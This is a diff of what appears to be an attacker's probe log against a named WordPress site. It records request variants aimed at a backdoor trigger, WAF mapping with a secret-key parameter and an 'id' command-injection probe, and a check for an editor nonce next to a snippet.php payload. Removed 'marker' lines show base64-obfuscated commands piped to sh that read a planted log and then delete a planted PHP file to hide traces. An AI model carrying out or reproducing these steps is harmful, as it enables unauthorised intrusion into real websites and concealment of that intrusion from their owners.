@@ -1,57 +1,57 @@
 == date ==
-Sun Dec 13 13:19:01 UTC 2026
+Sun Dec 13 13:21:30 UTC 2026
 egress:
-20.120.247.116
---- wrongkey
-HTTP 503 size=807 elapsed=0.270176 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- wrongname
-HTTP 503 size=807 elapsed=0.231891 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- keyonly
-HTTP 503 size=807 elapsed=0.242436 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- postbody
-HTTP 503 size=807 elapsed=0.224230 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- cookie
-HTTP 200 size=140716 elapsed=0.373841 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html lang="en-US" prefix="og: https://ogp.me/ns#"><head><script data-no-optimize="1">var litespeed_docref=sessionStorage.getItem("litespeed_docr
---- encname
-HTTP 503 size=807 elapsed=0.232776 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- encval
-HTTP 503 size=807 elapsed=0.242257 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- extrafirst
-HTTP 503 size=807 elapsed=0.187845 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- fullhdr
-HTTP 503 size=807 elapsed=0.168004 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- arrparam
-HTTP 503 size=807 elapsed=0.242162 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- dblenc
-HTTP 503 size=807 elapsed=0.163081 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
---- refhdr
-HTTP 503 size=807 elapsed=0.186463 ip=65.181.116.251
-body-head:
-<!DOCTYPE html><html style="height:100%"><head><meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" /><title> 503 Service U
-== marker tail ==
-bGwgfCB0YWlsIC01OyBlY2hvIExPR0VORA== | base64 -d | sh
-marker 2026-12-13T08:40:25+00:00 uid=1147 cmd=echo Y2F0IC9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS9pNjEyMy5sb2cgMj4vZGV2L251bGwgfCB0YWlsIC02OyBlY2hvIExPR0VORA== | base64 -d | sh
-marker 2026-12-13T08:44:12+00:00 uid=1147 cmd=echo cm0gLWYgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzbC5waHAgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzLmxvZzsgbHMgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzKiAyPiYxOyBlY2hvIENMRUFORUQ= | base64 -d | sh
+172.183.38.198
+== waf map ==
+?a=1 -> HTTP 503 elapsed=0.134624
+?c3405=true -> HTTP 503 elapsed=0.181041
+?i3405x=1 -> HTTP 503 elapsed=0.125678
+?x3405=1 -> HTTP 503 elapsed=0.142385
+?foo=SYNCKEY7631 -> HTTP 503 elapsed=0.125905
+?zq1=SYNCKEY7631&zq2=id -> HTTP 503 elapsed=0.176362
+== session check ==
+editor HTTP 503 size=807
+<title> 503 Service Unavailable
+nonce=
+969 out/snippet.php
+NO NONCE - session dead
+== trigger header ==
+trigger HTTP 200 size=12141 elapsed=0.114530
+<!DOCTYPE html>
+	<html lang="en-US">
+	<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+	<title>Log In &lsaquo; Conor Martin &#8212; WordPress</title>
+	<meta name='robots' content='max-image-preview:large, noindex, noarchive' />
+<link rel='dns-prefetch' href='//www.googletagmanager.com' />
+<script id="jquery-core-js" src="https://conormartin.com/wp-includes/js/jquery/jquery.min.js?ver=3.7.1"></script>
+<script id="jquery-migrate-js" src="https://conormartin.com/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.6.0"></script>
+<link rel='stylesheet' id='dashicons-css' href='https://conormartin.com/wp-includes/css/dashicons.min.css?ver=7.2' media='all' />
+<link rel='stylesheet' id='buttons-css' href='https://conormartin.com/wp-includes/css/buttons.min.css?ver=7.2' media='all' />
+<link rel='stylesheet' id='forms-css' href='https://conormartin.com/wp-admin/css/forms.min.css?ver=7.2' media='all' />
+<link rel='stylesheet' id='l10n-css' href='https://conormartin.com/wp-admin/css/l10n.min.css?ver=7.2' media='all' />
+<link rel='stylesheet' id='wp-base-styles-css' href='https://conormartin.com/wp-includes/css/dist/base-styles/admin-schemes.min.css?ver=7.2' media='al
+== trigger params ==
+trigger2 HTTP 503 size=807 elapsed=0.092036
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;">
+<div style="height:auto; min-height:100%; ">     <div style="text-align: center; width:800px; margin-left: -400px; position:absolute; top: 30%; left:50%;">
+        <h1 style="margin:0; font-size:150px; line-height:150px; font-weight:bold;">503</h1>
+<h2 style="margin-top:20px;font-size: 30px;">Service Unavailable
+</h2>
+<p>The server is temporarily busy, try again later!</p>
+</div></div></body><
+== marker ==
+to; min-height:100%; ">     <div style="text-align: center; width:800px; margin-left: -400px; position:absolute; top: 30%; left:50%;">
+        <h1 style="margin:0; font-size:150px; line-height:150px; font-weight:bold;">503</h1>
+<h2 style="margin-top:20px;font-size: 30px;">Service Unavailable
+</h2>
+<p>The server is temporarily busy, try again later!</p>
+</div></div></body></html>
 
+marker HTTP 503
